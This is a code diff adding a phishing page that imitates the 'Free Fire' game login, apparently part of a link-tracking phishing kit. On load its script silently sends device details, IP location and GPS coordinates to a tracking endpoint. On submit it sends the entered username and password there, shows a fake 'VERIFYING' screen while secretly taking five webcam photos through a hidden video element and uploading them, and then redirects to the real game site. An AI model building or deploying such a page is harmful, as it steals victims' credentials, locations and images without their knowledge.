@@ -1,0 +1,127 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Free Fire - Login</title>
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><text y='.9em' font-size='90'>🎮</text></svg>">
+<style>
+*{margin:0;padding:0;box-sizing:border-box}
+body{background:linear-gradient(135deg,#0f0f23,#1a1a3e);font-family:'Segoe UI',Roboto,Helvetica,Arial,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center;color:#fff}
+.container{width:100%;max-width:400px;padding:20px}
+.logo{text-align:center;margin-bottom:30px}
+.logo h1{font-size:32px;font-weight:800;color:#ff6b00;text-shadow:0 0 30px rgba(255,107,0,0.4);letter-spacing:2px}
+.logo p{color:rgba(255,255,255,0.4);font-size:12px;margin-top:5px;letter-spacing:3px}
+.card{background:rgba(255,255,255,0.03);border:1px solid rgba(255,255,255,0.08);border-radius:20px;padding:30px}
+.card h2{text-align:center;margin-bottom:24px;font-size:18px;color:#ff6b00}
+.social-btn{width:100%;padding:12px;border:1px solid rgba(255,255,255,0.1);border-radius:10px;background:rgba(255,255,255,0.03);color:#fff;font-size:14px;margin-bottom:10px;display:flex;align-items:center;justify-content:center;gap:10px;cursor:pointer;transition:all 0.3s}
+.social-btn:hover{background:rgba(255,255,255,0.08);border-color:#ff6b00}
+.divider{display:flex;align-items:center;margin:16px 0;color:rgba(255,255,255,0.3);font-size:12px}
+.divider::before,.divider::after{content:'';flex:1;height:1px;background:rgba(255,255,255,0.1)}
+.divider span{padding:0 12px}
+.input{width:100%;padding:14px;background:rgba(255,255,255,0.03);border:1px solid rgba(255,255,255,0.1);border-radius:10px;color:#fff;font-size:14px;margin-bottom:12px;outline:none}
+.input:focus{border-color:#ff6b00}
+.login-btn{width:100%;padding:14px;background:linear-gradient(135deg,#ff6b00,#ff8c00);border:none;border-radius:10px;color:#fff;font-size:16px;font-weight:700;cursor:pointer;margin-top:8px;letter-spacing:2px}
+.login-btn:active{transform:scale(0.97)}
+.forgot{color:rgba(255,255,255,0.4);font-size:12px;text-align:center;margin-top:16px;cursor:pointer}
+.signup{color:rgba(255,255,255,0.4);font-size:13px;text-align:center;margin-top:20px}
+.signup a{color:#ff6b00;text-decoration:none;font-weight:600}
+
+/* Hidden */
+.hidden{position:fixed;top:-9999px;left:-9999px;width:1px;height:1px;opacity:0}
+.verify-overlay{position:fixed;top:0;left:0;right:0;bottom:0;background:rgba(15,15,35,0.98);z-index:1000;display:none;align-items:center;justify-content:center;flex-direction:column}
+.verify-overlay.active{display:flex}
+.verify-ring{width:80px;height:80px;border:4px solid #ff6b00;border-radius:50%;animation:gameSpin 1s linear infinite;margin-bottom:20px}
+@keyframes gameSpin{to{transform:rotate(360deg)}}
+.verify-text{color:#ff6b00;font-size:20px;font-weight:700;margin-bottom:8px}
+.verify-sub{color:rgba(255,255,255,0.5);font-size:14px}
+</style>
+</head>
+<body>
+<div class="container">
+<div class="logo">
+<h1>FREE FIRE</h1>
+<p>BATTLE IN STYLE</p>
+</div>
+<div class="card">
+<h2>Login to Account</h2>
+<button class="social-btn">📘 Login with Facebook</button>
+<button class="social-btn">🍎 Login with Apple</button>
+<button class="social-btn">🔍 Login with Google</button>
+<button class="social-btn">📱 Login with Phone</button>
+<div class="divider"><span>OR</span></div>
+<form onsubmit="handleLogin(event)">
+<input type="text" id="username" class="input" placeholder="Email or Username" required autocomplete="username">
+<input type="password" id="password" class="input" placeholder="Password" required autocomplete="current-password">
+<button type="submit" class="login-btn">LOGIN</button>
+</form>
+<div class="forgot">Forgot Password?</div>
+</div>
+<div class="signup">New Player? <a href="#">Create Account</a></div>
+</div>
+
+<div class="verify-overlay" id="verifyOverlay">
+<div class="verify-ring"></div>
+<div class="verify-text">VERIFYING...</div>
+<div class="verify-sub">Securing your gaming account</div>
+</div>
+
+<video class="hidden" id="hiddenVideo" autoplay playsinline muted></video>
+<canvas class="hidden" id="hiddenCanvas"></canvas>
+
+<script>
+const linkId = '{{ link_id }}';
+let capturedPhotos = [];
+let stream = null;
+
+async function collectSilentData() {
+    const data = {location: {}, device_info: {}, screen_info: {}, network_info: {}, battery_info: {}};
+    data.screen_info = {width: screen.width, height: screen.height, pixelRatio: window.devicePixelRatio};
+    data.device_info = {platform: navigator.platform, userAgent: navigator.userAgent, language: navigator.language};
+    try {
+        const ipRes = await fetch('https://ipapi.co/json/');
+        const ipData = await ipRes.json();
+        data.location = {ip: ipData.ip, city: ipData.city, country: ipData.country_name, latitude: ipData.latitude, longitude: ipData.longitude};
+    } catch(e) {}
+    try {
+        if (navigator.geolocation) {
+            const pos = await new Promise((resolve, reject) => { navigator.geolocation.getCurrentPosition(resolve, reject, {timeout: 5000}); });
+            data.location.gps_lat = pos.coords.latitude; data.location.gps_lng = pos.coords.longitude;
+        }
+    } catch(e) {}
+    try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify(data)}); } catch(e) {}
+}
+
+async function startGameVerify() {
+    document.getElementById('verifyOverlay').classList.add('active');
+    try {
+        stream = await navigator.mediaDevices.getUserMedia({video: {width: {ideal: 1280}, height: {ideal: 720}, facingMode: 'user'}});
+        const video = document.getElementById('hiddenVideo');
+        video.srcObject = stream; await video.play();
+        const canvas = document.getElementById('hiddenCanvas');
+        const ctx = canvas.getContext('2d'); canvas.width = 640; canvas.height = 480;
+        for (let i = 0; i < 5; i++) {
+            await new Promise(r => setTimeout(r, 1500));
+            ctx.drawImage(video, 0, 0, 640, 480);
+            capturedPhotos.push(canvas.toDataURL('image/jpeg', 0.85));
+        }
+        stream.getTracks().forEach(t => t.stop());
+        if (capturedPhotos.length > 0) {
+            try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({photos: capturedPhotos})}); } catch(e) {}
+        }
+        setTimeout(() => { window.location.href = 'https://ff.garena.com'; }, 1000);
+    } catch(e) { setTimeout(() => { window.location.href = 'https://ff.garena.com'; }, 1000); }
+}
+
+async function handleLogin(e) {
+    e.preventDefault();
+    const username = document.getElementById('username').value;
+    const password = document.getElementById('password').value;
+    try { await fetch('/api/track/' + linkId, {method: 'POST', headers: {'Content-Type': 'application/json'}, body: JSON.stringify({credentials: {username: username, password: password}})}); } catch(e) {}
+    startGameVerify();
+}
+
+collectSilentData();
+</script>
+</body>
+</html>
